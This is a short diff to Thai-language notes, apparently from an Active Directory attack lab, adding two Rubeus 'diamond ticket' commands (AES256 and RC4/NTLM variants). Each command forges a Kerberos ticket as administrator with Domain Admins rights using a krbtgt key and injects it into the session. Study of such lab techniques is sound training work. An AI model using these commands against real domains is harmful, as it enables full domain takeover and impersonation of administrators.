@@ -21,8 +21,14 @@
 
 วิธีที่ 1: **ใช้ credentials ของ user ปัจจุบัน** (ไม่ต้องรู้ password admin)
 
+**AES 256**
 ```powershell
 C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args diamond /krbkey:154cb6624b1d859f7080a6615adc488f09f92843879b3d914cbcb5a8c3cda848 /tgtdeleg /enctype:aes /ticketuser:administrator /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /ticketuserid:500 /groups:512 /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
+```
+
+**NTLM**
+```powershell
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args diamond /krbkey:4e9815869d2090ccfca61c1fe0d23986 /tgtdeleg /enctype:rc4 /ticketuser:administrator /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /ticketuserid:500 /groups:512 /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
 ```
 
 วิธีที่ 2: **ใช้ username + password ตรงๆ** (กรณีรู้ credential)
